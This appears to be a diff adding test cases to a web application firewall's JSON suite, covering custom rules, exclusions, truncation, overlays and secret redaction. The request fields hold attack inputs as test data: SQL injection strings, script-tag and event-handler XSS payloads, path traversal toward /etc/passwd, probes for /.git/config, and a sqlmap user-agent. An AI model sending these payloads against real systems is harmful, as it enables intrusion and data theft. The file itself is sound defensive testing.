+      "body": "1 UNION SELECT password FROM users",
+      "expected_action": "deny",
+      "expected_category": "sqli"
+    },
+    {
+      "id": "custom-12-observe-action-in-deny-mode",
+      "config": {
+        "mode": "deny",
+        "custom_rules": [{
+          "id": "cr-shadow-probe",
+          "action": "observe",
+          "conditions": [
+            {"field": "query", "operator": "contains", "value": "canary=1"}
+          ]
+        }]
+      },
+      "method": "GET",
+      "path": "/api/feed",
+      "query": "canary=1",
+      "expected_action": "observe",
+      "expected_category": "custom"
+    },
+    {
+      "id": "custom-13-score-below-threshold-allows",
+      "config": {
+        "mode": "deny",
+        "profile": "balanced",
+        "custom_rules": [{
+          "id": "cr-soft-signal",
+          "action": "score",
+          "score": 3,
+          "conditions": [
+            {"field": "query", "operator": "contains", "value": "suspicious=1"}
+          ]
+        }]
+      },
+      "method": "GET",
+      "path": "/api/items",
+      "query": "suspicious=1",
+      "expected_action": "allow"
+    },
+    {
+      "id": "custom-14-score-combined-reaches-threshold",
+      "config": {
+        "mode": "deny",
+        "profile": "balanced",
+        "custom_rules": [
+          {
+            "id": "cr-soft-a",
+            "action": "score",
+            "score": 3,
+            "conditions": [{"field": "query", "operator": "contains", "value": "a=1"}]
+          },
+          {
+            "id": "cr-soft-b",
+            "action": "score",
+            "score": 2,
+            "conditions": [{"field": "query", "operator": "contains", "value": "b=2"}]
+          }
+        ]
+      },
+      "method": "GET",
+      "path": "/api/items",
+      "query": "a=1&b=2",
+      "expected_action": "deny",
+      "expected_category": "custom"
+    },
+    {
+      "id": "excl-01-group-xss-path-prefix",
+      "config": {
+        "mode": "deny",
+        "exclusions": [{
+          "id": "ex-articles-xss",
+          "rule_group": "xss",
+          "path_prefix": "/api/articles",
+          "method": "POST"
+        }]
+      },
+      "method": "POST",
+      "path": "/api/articles/10",
+      "body": "<script>alert(1)</script><img src=x onerror=alert(1)>",
+      "expected_action": "allow"
+    },
+    {
+      "id": "excl-02-group-xss-method-mismatch-denies",
+      "config": {
+        "mode": "deny",
+        "exclusions": [{
+          "id": "ex-articles-xss",
+          "rule_group": "xss",
+          "path_prefix": "/api/articles",
+          "method": "POST"
+        }]
+      },
+      "method": "GET",
+      "path": "/api/articles/10",
+      "query": "q=<script>alert(1)</script>",
+      "expected_action": "deny",
+      "expected_category": "xss"
+    },
+    {
+      "id": "excl-03-host-and-entry-scoped",
+      "config": {
+        "mode": "deny",
+        "exclusions": [{
+          "id": "ex-cms-entry",
+          "rule_group": "xss",
+          "path": "/editor/save",
+          "host": "cms.example.com",
+          "entry_id": "entry-cms-1"
+        }]
+      },
+      "method": "POST",
+      "path": "/editor/save",
+      "headers": "host: cms.example.com",
+      "entry_id": "entry-cms-1",
+      "body": "<svg onload=alert(1)>",
+      "expected_action": "allow"
+    },
+    {
+      "id": "excl-04-traversal-immunity-public-dotdot-admin",
+      "config": {
+        "mode": "deny",
+        "custom_rules": [{
+          "id": "cr-admin-guard",
+          "action": "deny",
+          "conditions": [{"field": "path", "operator": "contains", "value": "/admin"}]
+        }],
+        "exclusions": [{
+          "id": "ex-public-only",
+          "rule_id": "*",
+          "path_prefix": "/public"
+        }]
+      },
+      "method": "GET",
+      "path": "/public/../admin/secret",
+      "expected_action": "deny",
+      "expected_category": "custom"
+    },
+    {
+      "id": "trunc-01-allow-silent-clean",
+      "config": {"mode": "deny", "body_truncated_action": "allow_silent"},
+      "method": "POST",
+      "path": "/upload",
+      "body": "clean-prefix-payload-bytes",
+      "body_truncated": true,
+      "expected_action": "allow"
+    },
+    {
+      "id": "trunc-02-allow-silent-catches-prefix-attack",
+      "config": {"mode": "deny", "body_truncated_action": "allow_silent"},
+      "method": "POST",
+      "path": "/upload",
+      "body": "prefix-<script>alert(1)</script>-rest",
+      "body_truncated": true,
+      "expected_action": "deny",
+      "expected_category": "xss"
+    },
+    {
+      "id": "trunc-03-observe-skip",
+      "config": {"mode": "deny", "body_truncated_action": "observe_skip"},
+      "method": "POST",
+      "path": "/upload",
+      "body": "clean-prefix-payload-bytes",
+      "body_truncated": true,
+      "expected_action": "observe"
+    },
+    {
+      "id": "trunc-04-deny-truncated",
+      "config": {"mode": "deny", "body_truncated_action": "deny"},
+      "method": "POST",
+      "path": "/upload",
+      "body": "clean-prefix-payload-bytes",
+      "body_truncated": true,
+      "expected_action": "deny"
+    },
+    {
+      "id": "overlay-01-structured-strict-custom-status",
+      "config": {"mode": "observe", "profile": "relaxed"},
+      "overlay": {
+        "mode": "deny",
+        "profile": "strict",
+        "anomaly_threshold": 3,
+        "block_response": {"status_code": 451, "message": "Blocked for compliance"}
+      },
+      "method": "GET",
+      "path": "/actuator/heapdump",
+      "expected_action": "deny",
+      "expected_category": "sensitive_file"
+    },
+    {
+      "id": "overlay-02-structured-disabled-group-and-exclusion",
+      "config": {"mode": "deny", "profile": "balanced"},
+      "overlay": {
+        "disabled_groups": ["xss"],
+        "exclusions": [{"id": "ov-ex-1", "rule_id": "managed-sqli-or-1equal", "path_prefix": "/legacy"}]
+      },
+      "method": "POST",
+      "path": "/legacy/form",
+      "query": "q=1 OR 1=1",
+      "body": "<script>alert(1)</script>",
+      "expected_action": "allow"
+    },
+    {
+      "id": "overlay-03-mode-off-bypass",
+      "config": {"mode": "deny", "profile": "strict"},
+      "overlay": {"mode": "off"},
+      "method": "GET",
+      "path": "/../../etc/passwd",
+      "query": "q=1 UNION SELECT 1",
+      "expected_action": "allow"
+    },
+    {
+      "id": "legacy-01-v024-config-deny-and-exclude",
+      "config": {
+        "mode": "deny",
+        "custom_rules": [{"id": "leg-rule", "target": "path", "needle": "/secret"}],
+        "exclusions": [{"rule_id": "leg-rule", "path_prefix": "/public"}]
+      },
+      "method": "GET",
+      "path": "/private/secret",
+      "expected_action": "deny",
+      "expected_category": "custom"
+    },
+    {
+      "id": "legacy-02-v024-config-excluded",
+      "config": {
+        "mode": "deny",
+        "custom_rules": [{"id": "leg-rule", "target": "path", "needle": "/secret"}],
+        "exclusions": [{"rule_id": "leg-rule", "path_prefix": "/public"}]
+      },
+      "method": "GET",
+      "path": "/public/secret",
+      "expected_action": "allow"
+    },
+    {
+      "id": "legacy-03-v024-overlay-deny",
+      "config": {"mode": "observe"},
+      "overlay": {"mode": "deny"},
+      "method": "GET",
+      "path": "/.git/config",
+      "expected_action": "deny",
+      "expected_category": "sensitive_file"
+    },
+    {
+      "id": "legacy-04-v024-overlay-observe",
+      "config": {"mode": "deny"},
+      "overlay": {"mode": "observe"},
+      "method": "GET",
+      "path": "/.git/config",
+      "expected_action": "observe",
+      "expected_category": "sensitive_file"
+    },
+    {
+      "id": "redact-01-authorization-header-and-cookie",
+      "config": {"mode": "deny"},
+      "method": "GET",
+      "path": "/api/secure",
+      "headers": "host: app.example.com\nauthorization: Bearer SuperSecretAuthToken9999\ncookie: session_id=TopSecretCookieVal8888\nuser-agent: sqlmap/1.8",
+      "expected_action": "deny",
+      "expected_category": "scanner_ua",
+      "forbid_leaks": ["SuperSecretAuthToken9999", "TopSecretCookieVal8888"]
+    },
+    {
+      "id": "redact-02-json-password-and-token-body",
+      "config": {"mode": "deny"},
+      "method": "POST",
+      "path": "/api/login",
+      "headers": "host: app.example.com\ncontent-type: application/json",
+      "body": "{\"password\":\"MySuperSecretPass!99\",\"api_key\":\"sk_live_secret_987654\",\"note\":\"<script>alert(1)</script>\"}",
+      "expected_action": "deny",
+      "expected_category": "xss",
+      "forbid_leaks": ["MySuperSecretPass!99", "sk_live_secret_987654"]
+    },
+    {
+      "id": "redact-03-jwt-in-query-and-body",
+      "config": {"mode": "deny"},
+      "method": "POST",
+      "path": "/api/token",
+      "query": "token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIn0.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c&q=1+UNION+SELECT+1",
+      "expected_action": "deny",
+      "expected_category": "sqli",
+      "forbid_leaks": ["eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9", "SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c"]
+    }
+  ]
+}
